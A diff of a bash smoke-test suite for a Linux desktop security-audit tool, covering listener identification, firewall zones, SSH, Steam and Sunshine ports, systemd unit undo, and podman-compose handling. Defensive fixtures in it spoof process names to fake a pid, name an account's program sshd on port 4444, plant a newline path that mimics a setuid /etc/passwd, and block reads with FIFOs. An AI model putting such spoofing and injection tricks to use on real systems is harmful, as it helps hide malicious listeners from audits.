@@ -706,7 +706,8 @@ echo "== 5b. the malware scan and ClamAV's setup"
         local who="$1"; shift
         case "$1" in
             xdg-user-dir) printf '%s' "$UH" ;;
-            timeout) printf '%s %s\n' "$who" "$*" >> "$W/clam-scans"
+            clamscan|clamdscan|flatpak) [[ "$1" != flatpak || "${2:-}" == run ]] || return 1
+                     printf '%s %s%s\n' "$who" "${_AS_USER_SECS:+timeout ${_AS_USER_SECS} }" "$*" >> "$W/clam-scans"
                      if [[ "$who" == "${U}2" && -n "${SCAN_OUT2:-}" ]]; then printf '%s' "$SCAN_OUT2"; return "$SCAN_RC2"; fi
                      printf '%s' "$SCAN_OUT"; return "$SCAN_RC" ;;
         esac
@@ -1141,7 +1142,8 @@ WARNING: downloadFile: Unexpected response (410) from https://b.example/b.ndb"; 
         case "$1" in
             xdg-user-dir) printf '%s' "$UH" ;;
             test) [[ -n "$REACH" ]] ;;
-            timeout) printf '%s %s\n' "$who" "$*" >> "$W/clam-scans"; printf '%s' "$SCAN_OUT"; return "$SCAN_RC" ;;
+            clamscan|clamdscan|flatpak) [[ "$1" != flatpak || "${2:-}" == run ]] || return 1
+                     printf '%s %s%s\n' "$who" "${_AS_USER_SECS:+timeout ${_AS_USER_SECS} }" "$*" >> "$W/clam-scans"; printf '%s' "$SCAN_OUT"; return "$SCAN_RC" ;;
         esac
     }
     # fi_ TITLE — the index of the first finding whose title starts with TITLE (99: none).
@@ -2120,7 +2122,9 @@ $(cat "$W/ssh-fix.sh")" 2> "$W/ssh-link.err"; rc=$?
     # does not end remote logins. A port forwarded by one login (listened on
     # by sshd-session) is not the server's. Unticked, the zone's ssh
     # service goes too.
-    ( fwr_zones 'FedoraWorkstation|default,active|default|enp5s0||0|1025-65535/tcp||ssh|1025-65535/tcp|'
+    # (These listeners have no process here: _daemon_is says which are real.)
+    ( _daemon_is() { [[ "$1" == sshd ]]; }
+      fwr_zones 'FedoraWorkstation|default,active|default|enp5s0||0|1025-65535/tcp||ssh|1025-65535/tcp|'
       _listeners() { printf 'tcp\t*\t10117\tsshd\t7615\t\ntcp\t*\t5555\tsshd-session\t7700\t\ntcp\t127.0.0.1\t2022\tsshd\t7615\tlo\n'; }
       apply_change() { printf '%s\n' "$1" > "$W/sshp-fw.sh"; return 1; }
       ui_checklist() { shift; while [[ $# -ge 3 ]]; do printf '%s|%s\n' "$1" "$(_ui_item_part "$2" 0)" >> "$W/sshp-rows"; echo "$1"; shift 3; done; }
@@ -2294,7 +2298,7 @@ EOF
         F_NOW=(); F_AFTER=(); F_WARN=(); F_VERIFY=(); F_RECHECK=()
         FINDINGS_FILE=""; DESKTOP_USER="$U"; USE_DEV=1; CURRENT_CHECK=check_containers
         _unit_active() { return 1; }    # Docker installed, not running
-        _as_desktop_user() { printf 'game\t0.0.0.0:27015->27015/udp\nweb\t0.0.0.0:8080->80/tcp\n'; }
+        _user_out() { printf 'game\t0.0.0.0:27015->27015/udp\nweb\t0.0.0.0:8080->80/tcp\n'; }
         _reachable() { [[ "$1/$3" == udp/27015 ]]; }
         check_containers
         for i in "${!F_TITLE[@]}"; do printf '%s|%s|%s\n' "${F_TITLE[$i]}" "${F_FIX[$i]}" "${F_DETAIL[$i]//$'\n'/ }"; done > "$W/rootless.txt"
@@ -4083,8 +4087,9 @@ DOCKER
         CHECK_TITLE["check_t"]="T"
         printf 'check_t\t# thing(s) [a,b]\t2026-10-01\t\tmedium\n' > "$KS/expected"; kept_load
         [[ "$(_recheck check_t | tr '\n' ' ')" == $'status\tok x:check_t | # thing(s)\ta,b ' ]] && echo "expected-recheck-skips-expected"
-        # The report has an "Expected (not counted)" section.
-        reset_findings; CURRENT_CHECK=check_sudo
+        # The report has an "Expected (not counted)" section. (The findings
+        # start over, so the dashboard's index of them does too.)
+        reset_findings; _CF_READY=0; CURRENT_CHECK=check_sudo
         finding medium "sudo <b>works</b> without a password" d m true; CHECK_STATUS["check_sudo"]=fail
         printf 'check_sudo\tsudo <b>works</b> without a password\t2026-11-12\t\tmedium\n' > "$KS/expected"; kept_load; kept_apply
         # (write_reports is stubbed above: take the real one.)
@@ -4102,6 +4107,18 @@ DOCKER
         printf '{"check_id": "check_sudo", "title": "sudo <b>works</b> without a password", "status": "medium", "evidence": "", "time": "x"}\n' > "$KS/history/findings-exp1.jsonl"
         compute_delta
         [[ ${#DELTA_GONE[@]} -eq 0 && ${#DELTA_NEW[@]} -eq 0 ]] && echo "expected-not-resolved-not-new"
+        # A check that got only part of the way: what it did not look at is
+        # not "resolved", and not "new" in the next full check-up.
+        (
+            STATE_DIR="$KS/part"; mkdir -p "$KS/part/history"
+            full() { finding low "one" d m; finding low "two" d m; }
+            half() { finding low "one" d m; mark_partial "a file"; }
+            none() { mark_partial "a file"; }
+            run_() { reset_findings; CHECK_FAILED=(); CHECK_SKIPPED=(); CHECK_ERRORS=(); RUN_ID="$1"; FINDINGS_FILE="$KS/part/history/findings-$1.jsonl"
+                     eval "check_t() { $2; }"; _run_check check_t > /dev/null; compute_delta; printf '%s:%s:%s ' "$1" "${#DELTA_GONE[@]}" "${#DELTA_NEW[@]}"; }
+            out=$(run_ r1 full; run_ r2 half; run_ r3 full; run_ r4 none; run_ r5 full; run_ r6 'finding low "one" d m; false; true'; run_ r7 full; run_ r8 'finding low "one" d m')
+            [[ "$out" == "r1:0:0 r2:0:0 r3:0:0 r4:0:0 r5:0:0 r6:0:0 r7:0:0 r8:1:0 " ]] && echo "partial-not-resolved-not-new" || echo "partial: $out"
+        )
         # Settings: every entry is listed, also one no problem matches, and
         # one can be removed there.
         printf 'check_sudo\tsudo <b>works</b> without a password\t2026-11-12\t\tmedium\ncheck_other\tSomething #\t2026-11-01\t\t\n' > "$KS/expected"; kept_load
@@ -4425,8 +4442,8 @@ DOCKER
         ! _expected_item_saved 0 x && _expected_item_saved 1 x && echo "expected-item-saved-title-literal"
         # D. More problems name what they are about.
         n=0
-        grep -q 'badk+=("system: ${f} ($(_content_hash < "$f"))")' "$HERE/../checks/deep.sh" && n=$((n + 1))
-        [[ "$(grep -c 'badk+=("${u}: ${f} ($(_user_cat "$u" "$f" | _content_hash))")' "$HERE/../checks/deep.sh")" == 3 ]] && n=$((n + 1))
+        grep -q '_autostart_add "system: ${f}" "system: ${f}"' "$HERE/../checks/deep.sh" && n=$((n + 1))
+        [[ "$(grep -c '_autostart_add "${u}: .*" "${u}: ${f}" ' "$HERE/../checks/deep.sh")" == 3 ]] && n=$((n + 1))
         grep -q 'finding_keep_key "${badk\[@\]}"' "$HERE/../checks/deep.sh" && n=$((n + 1))
         grep -q 'finding_keep_key "${zkeys\[@\]}"' "$HERE/../checks/network.sh" && n=$((n + 1))
         grep -q 'finding_keep_key "${fkeys\[@\]}"' "$HERE/../checks/system.sh" && n=$((n + 1))
@@ -5023,6 +5040,226 @@ DOCKER
                 "$SCRIPT_DIR/lib/fwreach.py" "$(< "$W/v6o/spec")" \
             && echo "fwr-load-spec-v6-bracketed"
     )
+
+    # ---- A listener's name proves nothing.
+    # A program picks its own name; ss's text around it is not to be trusted.
+    (
+        AUDIT_ROOT="$W/v6o"
+        ss() {
+            printf '%s\n' 'tcp   LISTEN 0 5 0.0.0.0:7001 0.0.0.0:* users:(("sshd",pid=1,",pid=71,fd=3))' \
+                'tcp   LISTEN 0 5 0.0.0.0:7002 0.0.0.0:* users:(("",pid=1,fd=3),(",pid=72,fd=3))' \
+                'tcp   LISTEN 0 5 0.0.0.0:7003 0.0.0.0:* users:(("a b",pid=73,fd=3),("sshd",pid=1,fd=4))' \
+                'tcp   LISTEN 0 5 0.0.0.0:7004 0.0.0.0:*'
+        }
+        [[ "$(_listeners)" == $'tcp\t0.0.0.0\t7001\t?\t71\ntcp\t0.0.0.0\t7002\t?\t72\ntcp\t0.0.0.0\t7003\ta?b\t73\ntcp\t0.0.0.0\t7004\t?\t' ]] \
+            && echo "listener-name-cannot-fake-a-pid"
+    )
+    # Processes in a made-up /proc. Their programs are real files: root's in
+    # /usr, and an account's own.
+    (
+        IDR="$W/idproc"; IDU=$(mktemp -d /usr/local/lib/bda-smoke-id.XXXXXX); IDH="$W/idhome"; chmod 755 "$IDU"
+        mkdir -p "$IDR/proc" "$IDH"; AUDIT_ROOT="$IDR"; USE_SHARING=1; USE_MEDIA=0; DESKTOP_USER=""
+        for f in sshd sshd-session kdeconnectd dnsmasq python3.14 docker-proxy; do : > "$IDU/$f"; done
+        for f in sshd steam steamwebhelper python3.14 sunshine-2025.924 spotify localsend_app; do : > "$IDH/$f"; done
+        chown -R "$U" "$IDH"
+        # idproc PID UID PROGRAM CGROUP
+        idproc() {
+            mkdir -p "$IDR/proc/$1"; printf 'Name:\tx\nUid:\t%s\t%s\t%s\t%s\n' "$2" "$2" "$2" "$2" > "$IDR/proc/$1/status"
+            ln -sfn "$3" "$IDR/proc/$1/exe"; printf '0::%s\n' "$4" > "$IDR/proc/$1/cgroup"
+        }
+        usr="/user.slice/user-1777.slice/user@1777.service/app.slice/x.scope"
+        idproc 10 0 "$IDU/sshd" /system.slice/sshd.service
+        idproc 11 1777 "$IDH/sshd" "$usr"                      # an account's program named sshd
+        idproc 12 1777 "$IDU/sshd" "$usr"                      # the system's, started by an account
+        idproc 13 0 "$IDH/sshd" /system.slice/x.service        # root runs an account's file
+        idproc 14 0 "$IDU/sshd" "/system.slice/docker-$(printf 'c%.0s' {1..64}).scope"
+        idproc 15 0 "$IDU/python3.14" /system.slice/x.service  # root's Python named sshd
+        idproc 16 1777 "$IDU/sshd-session" "$usr"
+        idproc 17 65534 "$IDU/dnsmasq" /system.slice/libvirtd.service
+        idproc 20 1777 "$IDH/steam" "$usr"
+        idproc 21 1777 "$IDH/python3.14" "$usr"                # a script or link named steam
+        idproc 22 1777 "$IDH/steamwebhelper" "$usr"
+        idproc 23 1777 "$IDU/kdeconnectd" "$usr"
+        idproc 24 1777 "$IDH/sunshine-2025.924" "$usr"         # what LizardByte's sunshine links to
+        idproc 25 1777 "$IDH/spotify" "$usr"
+        idproc 26 1777 "$IDH/localsend_app" "$usr"
+        idproc 27 0 "$IDU/docker-proxy" /system.slice/docker.service
+        kn() { local o rc=0; o=$(_listener_known "$@") || rc=$?; [[ $rc -ne 0 || -n "$o" ]] && printf '%s' "$rc"; }
+        # is EXPECTED-STATUS ARGS...
+        good=1
+        is() { local want="$1" got; shift; got=$(kn "$@"); [[ "$got" == "$want" ]] || { good=0; echo "  (id: $* gave $got, not $want)" >&2; }; }
+        is 0 sshd 2222 tcp 10; is 2 sshd 22 tcp 11; is 2 sshd 2222 tcp 12; is 2 sshd 22 tcp 13; is 2 sshd 22 tcp 14
+        is 2 sshd 22 tcp 15; is 2 sshd-session 5555 tcp 16; is 0 dnsmasq 53 udp 17
+        is 2 systemd 22 tcp 11
+        [[ $good -eq 1 ]] && echo "daemon-name-needs-the-system-program"
+        # What Steam, KDE Connect, Sunshine, Spotify and LocalSend do on a
+        # normal PC stays expected (voice chat and streams on a UDP port the
+        # kernel chose too); another port, or another program, does not.
+        good=1
+        for a in "steam 27036 tcp 20" "steam 27036 udp 20" "steam 27040 tcp 20" "steam 45678 udp 20" "steamwebhelper 40001 udp 22" \
+                 "kdeconnectd 1716 tcp 23" "kdeconnectd 1716 udp 23" "kdeconnectd 1739 tcp 23" "sunshine 47989 tcp 24" "sunshine 47990 tcp 24" \
+                 "sunshine 48010 tcp 24" "sunshine 47998 udp 24" "spotify 57621 udp 25" "spotify 39999 tcp 25" "localsend_app 53317 tcp 26"; do
+            # shellcheck disable=SC2086
+            is 0 $a
+        done
+        is 2 steam 8080 tcp 20; is 2 steam 45678 tcp 20; is 2 steam 27036 tcp 21; is 2 kdeconnectd 4444 tcp 23; is 2 sunshine 3000 tcp 24
+        [[ $good -eq 1 && "$(_listener_known steam 27036 tcp 21)" == *"named like Steam, but the program it runs is python3.14" ]] && echo "app-name-needs-its-program-and-ports"
+        # A process that has ended says nothing by itself: its usual port
+        # stays expected, an unusual one is judged like any other program's.
+        good=1
+        is 0 sshd 22 tcp 99; is 2 sshd 4444 tcp 99; is 0 steam 27036 tcp 99; is 0 sshd 22 tcp ""
+        [[ $good -eq 1 ]] && echo "ended-process-raises-no-alarm"
+        # Sunshine's ports follow from its port setting.
+        ( DESKTOP_USER="$U"; _sunshine_conf_dir() { echo "$IDH"; }
+          printf 'port = 50000\n' > "$IDH/sunshine.conf"; chown "$U" "$IDH/sunshine.conf"; chmod 755 "$IDH"
+          good=1; is 0 sunshine 50000 tcp 24; is 0 sunshine 49995 tcp 24; is 2 sunshine 47989 tcp 24; [[ $good -eq 1 ]] && echo "sunshine-own-port-setting" )
+        # The check: two programs named sshd and steam are listed as reachable,
+        # with what does not fit; the real ones are only noted.
+        fwr_fake open
+        _listeners() { printf 'tcp\t0.0.0.0\t%s\t%s\t%s\n' 22 sshd 10 4444 sshd 11 27036 steam 20 8080 steam 21 5355 systemd-resolve 21; }
+        F_SEV=(); F_TITLE=(); F_DETAIL=(); F_MANUAL=(); F_FIX=(); F_AFFECT=(); F_KEYX=(); CHECK_NOTE=(); _FEATURE_SEEN=(); FINDINGS_FILE=""; CHECK_ERRORS=()
+        CURRENT_CHECK=check_listening_services; _run_isolated check_listening_services > /dev/null 2>&1; CURRENT_CHECK=""
+        [[ "${F_TITLE[0]:-}" == "3 service(s) can be reached from your network" \
+           && "${F_DETAIL[0]}" == *"4444/tcp  sshd (pid 11"*"it is named like the SSH server, but it is not the one that came with the system"* \
+           && "${F_DETAIL[0]}" == *"8080/tcp  steam (pid 21"*"but the program it runs is python3.14"* && "${F_DETAIL[0]}" == *"5355/tcp  systemd-resolve (pid 21"* \
+           && "${F_DETAIL[0]}" != *"- 22/tcp"* && "${F_DETAIL[0]}" != *"- 27036/tcp"* && "${F_TITLE[*]}" != *LLMNR* \
+           && "${CHECK_NOTE[check_listening_services]}" == *"Expected: 22/tcp SSH (see the SSH check), 27036/tcp Steam"* && ${#CHECK_ERRORS[@]} -eq 0 ]] && echo "named-like-a-service-is-listed"
+        # Only the real SSH server's port is offered as "SSH logins".
+        _fwr_reset; _fwr_load; [[ "$(_ssh_ports)" == 22/tcp ]] && echo "ssh-ports-only-the-real-server"
+        # An account's "sshd" on one address does not hide behind the real
+        # one on another address of the same port.
+        ( eval "$(sed -n '/^_listeners() {/,/^}/p' "$HERE/../checks/network.sh")"
+          ss() { printf 'tcp LISTEN 0 5 %s:2222 0.0.0.0:* users:(("sshd",pid=%s,fd=3))\n' 192.168.1.5 10 192.168.1.6 11; }
+          F_SEV=(); F_TITLE=(); F_DETAIL=(); F_FIX=(); F_KEYX=(); CHECK_NOTE=(); CHECK_ERRORS=(); _fwr_reset
+          CURRENT_CHECK=check_listening_services; _run_isolated check_listening_services > /dev/null 2>&1
+          [[ "${F_DETAIL[0]:-}" == *"2222/tcp  sshd (pid 11"* && "${CHECK_NOTE[check_listening_services]:-}" == *"Expected: 2222/tcp SSH"* ]] && echo "same-name-same-port-both-seen" )
+        # Sunshine's settings (the account's file, which may be slow) are
+        # read once for all its ports, and not for a program that only has
+        # the name.
+        ( DESKTOP_USER="$U"; _sunshine_conf_dir() { echo "$IDH"; }; _sunshine_conf_get() { echo read >> "$W/sun-reads"; echo 47989; }
+          _user_unit_active() { return 1; }; _user_unit_state() { echo disabled; }; _flatpak_installed() { return 1; }; _MEDIA_LOOKED=1
+          reads() { : > "$W/sun-reads"; _fwr_reset; CURRENT_CHECK=check_listening_services; _run_isolated check_listening_services > /dev/null 2>&1; grep -c read "$W/sun-reads"; }
+          _listeners() { printf 'tcp\t0.0.0.0\t%s\tsunshine\t21\n' 3001 3002 3003; }; n=$(reads)
+          _listeners() { printf 'tcp\t0.0.0.0\t%s\tsunshine\t24\n' 47984 47989 47990 48010; }; n+=" $(reads)"
+          [[ "$n" == "0 1" ]] && echo "sunshine-settings-read-once" || echo "sunshine settings read: $n" )
+        rm -rf "$IDU"
+    )
+    # A program that only calls itself a container's forwarder.
+    (
+        AUDIT_ROOT="$W/fwdproc"; mkdir -p "$AUDIT_ROOT/proc/31" "$AUDIT_ROOT/proc/32"; USE_MEDIA=1; _CTR_OUT=()
+        ln -sfn /usr/bin/pasta.avx2 "$AUDIT_ROOT/proc/31/exe"; ln -sfn "$W/python3" "$AUDIT_ROOT/proc/32/exe"
+        _ctr_media_for_port() { echo jellyfin; }
+        [[ "$(_listener_known pasta 8096 tcp 31)" == "Jellyfin media server in a container" ]] \
+            && ! _listener_known pasta 8096 tcp 32 > /dev/null && echo "forwarder-name-needs-its-program"
+    )
+    # Turning units off: undo puts back how each one was when the fix ran,
+    # also after a fix that stopped half way. systemctl here keeps each
+    # unit's state in a file: "STARTS RUNS".
+    (
+        UD="$W/unitstate"; mkdir -p "$UD/bin" "$UD/s"; STATE_DIR="$UD/state"; RUN_ID=u; CURRENT_FINDING=0
+        cat > "$UD/bin/systemctl" << CTL
+#!/bin/bash
+d="$UD/s"; rt=""; now=0; a=()
+[[ "\$1" == --user ]] && shift 3
+CTL
+        cat >> "$UD/bin/systemctl" << 'CTL'
+v="$1"; shift
+for x in "$@"; do case "$x" in --runtime) rt=-runtime ;; --now) now=1 ;; --*) ;; *) a+=("$x") ;; esac; done
+echo "$v$rt ${a[*]}" >> "$d/calls"
+[[ "${CTL_FAIL:-}" == "$v ${a[0]}" ]] && exit 1
+for u in "${a[@]}"; do
+    [[ -f "$d/$u" ]] || exit 1
+    read -r s r < "$d/$u"
+    case "$v" in
+        is-enabled) echo "$s"; [[ "$s" == enabled* || "$s" == static ]]; exit ;;
+        is-active) echo "$r"; [[ "$r" == active ]]; exit ;;
+        enable) [[ "$s" == masked ]] && exit 1; s="enabled$rt"; [[ $now == 1 ]] && r=active ;;
+        disable) [[ "$s" == enabled* ]] && s=disabled; [[ $now == 1 ]] && r=inactive ;;
+        mask) s="masked$rt" ;; unmask) s=disabled ;;
+        start) [[ "$s" == masked* ]] && exit 1; r=active ;; stop) r=inactive ;;
+    esac
+    echo "$s $r" > "$d/$u"
+done
+CTL
+        chmod 755 "$UD/bin/systemctl"; export PATH="$UD/bin:$PATH"
+        apply_change() { printf '%s\n' "$1" > "$UD/fix"; printf '%s\n' "$2" > "$UD/undo"; }
+        # units FAIL A B — fix and undo with sshd.service in state A and
+        # sshd.socket in B; prints the state after the fix, then after undo.
+        units() {
+            echo "$2" > "$UD/s/sshd.service"; echo "$3" > "$UD/s/sshd.socket"
+            fix_disable_units sshd.service sshd.socket
+            CTL_FAIL="$1" bash -c "set -euo pipefail"$'\n'"$(< "$UD/fix")" > /dev/null 2>&1
+            paste -sd, "$UD/s/sshd.service" "$UD/s/sshd.socket" | paste -sd'|'
+            bash -c "${_UNDO_TRAP}"$'\n'"$(< "$UD/undo")" > /dev/null 2>&1 || echo "undo failed"
+            [[ "$(< "$UD/s/sshd.service")" == "$2" && "$(< "$UD/s/sshd.socket")" == "$3" ]] && echo same
+        }
+        good=1
+        for st in "enabled active|disabled inactive" "disabled active|disabled inactive" "enabled inactive|disabled active" \
+                  "enabled-runtime active|enabled inactive" "masked active|static active" "disabled inactive|masked-runtime active"; do
+            o=$(units "" "${st%|*}" "${st#*|}")
+            [[ "$o" == *$'\nsame' && "${o%%$'\n'*}" != *" active"* && "${o%%$'\n'*}" != *enabled* ]] || { good=0; echo "  (units: $st gave $o)" >&2; }
+        done
+        [[ $good -eq 1 ]] && echo "units-off-undo-restores-each-state"
+        # Stopped half way: before anything was changed, and after the first.
+        good=1
+        for f in "is-active sshd.socket" "disable sshd.socket" "stop sshd.service"; do
+            o=$(units "$f" "enabled active" "enabled inactive"); [[ "$o" == *$'\nsame' ]] || { good=0; echo "  (units: $f gave $o)" >&2; }
+        done
+        # An account's own services the same way.
+        echo "disabled active" > "$UD/s/sunshine.service"; fix_user_units_off "$U" sunshine.service
+        bash -c "set -euo pipefail"$'\n'"$(< "$UD/fix")" > /dev/null 2>&1; o=$(< "$UD/s/sunshine.service"); bash -c "$(< "$UD/undo")" > /dev/null 2>&1
+        [[ $good -eq 1 && "$o" == "disabled inactive" && "$(< "$UD/s/sunshine.service")" == "disabled active" ]] && echo "units-off-undo-after-half-a-fix"
+    )
+    # podman-compose gets the compose files' owner as HOME (they may say
+    # ${HOME}), but every podman it starts gets root's: root's podman takes
+    # programs to run from containers.conf in its HOME. In the fix, its test
+    # of the compose program, and the undo.
+    (
+        PD="$W/pchome"; mkdir -p "$PD/bin"; STATE_DIR="$PD/state"; mkdir -p "$STATE_DIR"; RUN_ID=p; CURRENT_FINDING=0; CHANGE_WARN=()
+        printf 'services:\n  web:\n    ports:\n      - 8080:80\n' > "$PD/compose.yml"; chown -R "$U" "$PD/compose.yml"
+        # Stand-ins: podman-compose hands its environment on, as the real one.
+        cat > "$PD/bin/podman-compose" << 'PC'
+#!/bin/bash
+p=podman; [[ "$1" == --podman-path ]] && p="$2"
+echo "compose HOME=$HOME USER=${USER:-}" >> "$PC_LOG"
+PODMAN_CONNECTIONS_CONF=/planted "$p" from-compose
+PC
+        printf '#!/bin/bash\n[[ "$*" != from-compose ]] || echo "podman HOME=$HOME XDG=${XDG_CONFIG_HOME:-} CONN=${PODMAN_CONNECTIONS_CONF:-}" >> "$PC_LOG"\ncase "$*" in *.Id*) echo cid ;; *Running*) echo true ;; esac\n' > "$PD/bin/podman"
+        chmod 755 "$PD/bin/"*; export PATH="$PD/bin:$PATH" PC_LOG="$PD/log" XDG_CONFIG_HOME="$UH/.config"
+        _compose_cmd() { echo "$PD/bin/podman-compose"; }
+        _ctr_fixable() { local IFS=$'\x1f'; local -a f=(compose "$U" "$PD" proj web "$PD/compose.yml" 8080 "" web cid "$PD/compose.yml"); printf '%s\n' "${f[*]}"; }
+        ui_checklist() { return 0; }
+        apply_change() { printf '%s\n' "${1//\/usr\/bin\/podman/$PD/bin/podman}" > "$PD/fix"; printf '%s\n' "${2//\/usr\/bin\/podman/$PD/bin/podman}" > "$PD/undo"; }
+        fix_containers_localhost 0 "podman|web"
+        good=1
+        for f in fix undo; do
+            : > "$PD/log"; bash -c "set -uo pipefail"$'\n'"$(< "$PD/$f")" > "$PD/out" 2>&1 || good=0
+            grep -qx "compose HOME=$UH USER=$U" "$PD/log" && grep -q '^podman HOME=' "$PD/log" \
+                && [[ "$(grep '^podman ' "$PD/log" | sort -u)" == 'podman HOME=/root XDG= CONN=' ]] || good=0
+        done
+        grep -q -- "- 8080:80" "$PD/compose.yml" && [[ $good -eq 1 ]] && echo "root-podman-never-reads-the-owners-home"
+    )
+    # What an account can hold up (a pipe in a file's place, a program that
+    # never answers) ends in time and is said, never taken for "all is well".
+    (
+        TD="$W/late"; mkdir -p "$TD"; chown "$U" "$TD"; DESKTOP_USER="$U"; USE_STREAMING=1; FINDINGS_FILE=""; F_SEV=(); F_TITLE=(); CHECK_NOTE=(); CHECK_SKIPPED=(); CHECK_ERRORS=()
+        runuser -u "$U" -- mkfifo "$TD/sunshine.conf" "$TD/sunshine_state.json"
+        _sunshine_installed() { return 0; }; _user_unit_state() { echo enabled; }; _user_unit_active() { return 0; }; _reachable() { return 1; }
+        _sunshine_conf_dir() { echo "$TD"; }
+        CURRENT_CHECK=check_game_streaming; t0=$SECONDS; _run_isolated check_game_streaming > /dev/null 2>&1
+        [[ $((SECONDS - t0)) -lt 30 && "${CHECK_SKIPPED[check_game_streaming]:-}" == *"Sunshine's settings"*"admin login"* && ${#F_TITLE[@]} -eq 0 && ${#CHECK_ERRORS[@]} -eq 0 \
+           && "${CHECK_NOTE[check_game_streaming]}" != *"(default)"* ]] && echo "sunshine-settings-not-read-is-said"
+        _sunshine_installed() { return 2; }; CHECK_SKIPPED=(); check_game_streaming > /dev/null 2>&1
+        [[ "${CHECK_SKIPPED[check_game_streaming]:-}" == *"not known whether Sunshine is installed"* ]] && echo "sunshine-unknown-is-not-absent"
+        _ctr_check_runs() { return 0; }; _ctr_ps_load() { _CTR_OUT=(); _CTR_LATE=("root's Podman"); }
+        CURRENT_CHECK=check_containers; _run_isolated check_containers > /dev/null 2>&1
+        [[ "${CHECK_SKIPPED[check_containers]:-}" == *"the containers of root's Podman"* && ${#CHECK_ERRORS[@]} -eq 0 ]] && echo "containers-list-late-is-said"
+        runuser -u "$U" -- mkfifo "$TD/compose.yml"
+        _ctr_plan() { printf 'compose\x1f%s\x1f%s\x1fp\x1fs\x1f%s\x1f80\x1f\x1fc\x1fid\n' "$U" "$TD" "$TD/compose.yml"; }; _compose_cmd() { echo x; }
+        _user_out_real=$(declare -f _user_out); eval "${_user_out_real/_user_out/_user_out_full}"; _user_out() { shift; _user_out_full 2 "$@"; }
+        [[ "$( { _ctr_fixable podman c > /dev/null; } 2>&1 )" == *"could not be read in time"* ]] && echo "compose-file-pipe-ends-in-time"
+    )
+    # ---- end of the listener, undo and compose tests
 
     # Container image names come from the user's own store: only plain
     # characters, at most 120 of them, reach root's dialogs and reports.
@@ -5855,7 +6092,7 @@ DOCKER
     mkdir -p "$UH/t6nl"$'\n'"/etc"
     : > "$UH/t6nl"$'\n'"/etc/passwd"; chmod 4755 "$UH/t6nl"$'\n'"/etc/passwd"
     t6files=(); t6odd=()
-    _deep_find t6files t6odd -type f -perm /6000
+    _deep_walk; _deep_split S t6files t6odd
     [[ " ${t6files[*]} " != *" /etc/passwd "* && "${t6odd[*]}" == *t6nl* ]] && echo "newline-path-not-split"
     rm -rf "$UH/t6nl"$'\n'
 
@@ -5902,7 +6139,7 @@ for m in backup-ok restore-ok symlink-restore-blocked symlink-backup-refused sec
  affects-in-use-first affects-html-escaped affects-tags affects-none-not-in-use fix-in-use-unticked ports-to-features \
  media-forwarder-published-ports media-stopped-container-in-zone-fix media-stopped-ticked-under-server-key media-running-container-published-ports media-published-unusual-ports-unticked media-wide-range-only-said media-container-without-ports-not-opened media-no-ports-open-port-own-row media-shared-network-listed-unticked media-stopped-containers-listed media-stopped-one-ps-per-engine media-paused-container-not-running media-container-network-of-another container-published-ports-read item-list-fixes-registered expected-mark-on-noexp-said dashboard-keep-action affects-change-not-unticked anticheat-lockdown-mark-only-when-added detect-honest-steam-and-servers sunshine-admin-port-not-streaming expected-reads-old-kept-file expected-not-scored-still-listed expected-any-problem-migrates-file expected-unmark-counts-at-once expected-worse-counts-again expected-items-add-up expected-new-item-counts-again expected-choices-applied expected-pick-saves-ticks expected-pick-preticks-and-untick-drops expected-worse-not-preticked ports-all-expected-nothing-blocked ports-blocked-by-policy-except-expected first-block-makes-the-policy-and-says-the-reload outside-rule-named-in-finding outside-rule-fix-left-to-manual zone-outside-rule-named listeners-read-from-helper forwarded-container-port-not-blocked forwarded-media-port-expected-with-use \
  forwarded-port-left-to-the-containers-check forwarded-port-not-offered-a-block rootless-port-is-a-problem-with-a-fix \
- rootless-port-expected-only-when-marked rootless-media-port-expected-with-use rootless-port-listed-once rootless-ports-same-with-containers-check zone-other-container-port-own-row-unticked port-fix-keeps-devices-and-leaves-forwards expected-recheck-skips-expected expected-report-section expected-not-resolved-not-new expected-settings-rows expected-settings-remove expected-settings-answer-checked expected-symlink-refused expected-not-root-locked expected-save-validates-lines port-process-named review-input-json review-fixes-chosen-or-list expected-same-title-new-rule-counts expected-names-keep-their-digits expected-multi-thing-findings-keyed expected-multi-thing-finding-run proc-info-read-with-care suid-item-is-the-file expected-ticks-saved-only-when-applied port-and-container-keys-name-what-makes-them-worse expected-port-other-program-counts-again expected-old-entries-carried-over expected-old-tick-note-only-with-list expected-old-itemless-entry-ticked expected-old-key-ambiguous-not-moved expected-item-keys-whole expected-port-items-carried-over expected-short-port-two-programs-not-carried expected-title-pattern-characters-literal expected-more-problems-keyed zone-list-ticks-apart suid-starts-unticked suid-list-says-what-ok-does port-key-same-in-fix source-zone-ports-told-apart source-zone-fix-targets-open-zones source-zone-network-is-everyone source-zone-ipv6-counts source-zone-in-firewall-finding source-zone-wide-is-a-finding source-zone-trusted-high-and-left source-zone-few-on-a-connection-said-once only-from-few-addresses-is-a-note only-from-wide-ipset-is-a-finding ports-one-row-per-port-all-zones recheck-says-fixed-and-expected remote-desktop-feature recheck-still-leaves-out-expected confirm-affects-only-what-changes undo-question-rich-in-window remote-desktop-not-by-name-alone expected-keys-literal port-key-keeps-the-path remote-desktop-the-program-itself expected-ticks-save-failure-said dashboard-button-counts-review ui-item-parts choose-input-json choose-answer-offered-only confirm-answer-checked check-answer-checked check-input-json check-page-fixes-offered-only port-close-risk firewall-list-no-low-only fix-item-maybe-medium confirm-fallback-and-close-skips dialog-answer-checked dialog-button-in-range \
+ rootless-port-expected-only-when-marked rootless-media-port-expected-with-use rootless-port-listed-once partial-not-resolved-not-new rootless-ports-same-with-containers-check zone-other-container-port-own-row-unticked port-fix-keeps-devices-and-leaves-forwards expected-recheck-skips-expected expected-report-section expected-not-resolved-not-new expected-settings-rows expected-settings-remove expected-settings-answer-checked expected-symlink-refused expected-not-root-locked expected-save-validates-lines port-process-named review-input-json review-fixes-chosen-or-list expected-same-title-new-rule-counts expected-names-keep-their-digits expected-multi-thing-findings-keyed expected-multi-thing-finding-run proc-info-read-with-care suid-item-is-the-file expected-ticks-saved-only-when-applied port-and-container-keys-name-what-makes-them-worse expected-port-other-program-counts-again expected-old-entries-carried-over expected-old-tick-note-only-with-list expected-old-itemless-entry-ticked expected-old-key-ambiguous-not-moved expected-item-keys-whole expected-port-items-carried-over expected-short-port-two-programs-not-carried expected-title-pattern-characters-literal expected-more-problems-keyed zone-list-ticks-apart suid-starts-unticked suid-list-says-what-ok-does port-key-same-in-fix source-zone-ports-told-apart source-zone-fix-targets-open-zones source-zone-network-is-everyone source-zone-ipv6-counts source-zone-in-firewall-finding source-zone-wide-is-a-finding source-zone-trusted-high-and-left source-zone-few-on-a-connection-said-once only-from-few-addresses-is-a-note only-from-wide-ipset-is-a-finding 